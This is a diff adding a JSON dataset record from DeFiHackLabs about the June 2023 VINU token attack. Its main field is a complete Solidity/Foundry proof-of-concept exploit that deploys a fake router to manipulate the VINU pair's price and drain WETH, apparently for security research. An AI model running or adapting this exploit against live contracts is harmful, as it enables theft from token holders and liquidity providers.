@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20230601_vinu",
+  "slug": "vinu_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "VINU",
+  "attack_date": "2023-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "VINU - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~6k USD$\n// Attacker : https://etherscan.io/address/0x9748c8540a5f752ba747f1203ac13dae789033de\n// Attack Contract : https://etherscan.io/address/0xf73b8ea8838cba9148fb182e267a000f7cfba8dd\n// Attack Tx : https://etherscan.io/tx/0xaf46a42fe1ed7193b25c523723dc047c7500e50a00ecb7bbb822d665adb3e1f3\n\n// @Analysis\n// https://twitter.com/hexagate_/status/1666051854386511873?cxt=HHwWgoC24bPVgJ8uAAAA\n\ninterface IVINU is IERC20 {\n    function addLiquidityETH(address routerAddr, address lprAddr, address devAddr) external;\n}\n\ncontract VinuTest is Test {\n    // Viral INU token\n    IVINU VINU = IVINU(0xF7ef0D57277ad6C2baBf87aB64bA61AbDd2590D2);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    Uni_Router_V2 UniswapV2Router02 = Uni_Router_V2(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0xa8AF8ac7aCd97095c0d73eD51E30564d52b19cd8);\n    address private constant flashbotsAddress = 0xDAFEA492D9c6733ae3d56b7Ed1ADB60692c98Bc5;\n    Router FakeRouter;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        deal(address(this), 0.5 ether);\n        cheats.createSelectFork(\"mainnet\", 17_421_006);\n        cheats.label(address(VINU), \"VINU\");\n        cheats.label(address(WETH), \"WETH\");\n        cheats.label(address(UniswapV2Router02), \"UniswapV2Router02\");\n        cheats.label(flashbotsAddress, \"flashbotsAddress\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Attacker's contract ETH balance before attack\", address(this).balance, 18);\n\n        emit log_named_decimal_uint(\n            \"Attacker's contract WETH balance before attack\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n\n        address[] memory path = new address[](2);\n        path[0] = address(WETH);\n        path[1] = address(VINU);\n        UniswapV2Router02.swapExactETHForTokens{value: 0.1 ether}(0, path, address(this), block.timestamp + 100);\n\n        // Deploying fake Router contract\n        FakeRouter = new Router();\n\n        // Manipulating the price of VINU\n        for (uint256 i; i < 4; ++i) {\n            VINU.addLiquidityETH(address(FakeRouter), address(this), address(Pair));\n        }\n        Pair.sync();\n        uint256 amountIn = VINU.balanceOf(address(this));\n        VINU.transfer(address(Pair), VINU.balanceOf(address(this)));\n\n        (uint112 reserveWETH, uint112 reserveVINU,) = Pair.getReserves();\n        flashbotsAddress.call{value: 0.000000001 ether}(\"\");\n        uint256 amountOut = UniswapV2Router02.getAmountOut(amountIn, reserveVINU, reserveWETH);\n\n        Pair.swap(amountOut, 0, address(this), \"\");\n\n        emit log_named_decimal_uint(\"Attacker's contract ETH balance after attack\", address(this).balance, 18);\n\n        emit log_named_decimal_uint(\n            \"Attacker's contract WETH balance after attack\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n    }\n}\n\ncontract Router {\n    address private constant wethAddr = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\n\n    function factory() external view returns (address) {\n        return address(this);\n    }\n\n    function WETH() external view returns (address) {\n        return wethAddr;\n    }\n\n    function approve(address spender, uint256 amount) external returns (bool) {\n        return true;\n    }\n\n    function createPair(address tokenA, address tokenB) external returns (address) {\n        return address(this);\n    }\n\n    function addLiquidityETH(\n        address token,\n        uint256 amountTokenDesired,\n        uint256 amountTokenMin,\n        uint256 amountETHMin,\n        address to,\n        uint256 deadline\n    ) external returns (uint256 amountA, uint256 amountB, uint256 liquidity) {\n        return (0, 0, 0);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-06/VINU_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/hexagate_/status/1666051854386511873?cxt=HHwWgoC24bPVgJ8uAAAA"
+    ]
+  }
+}
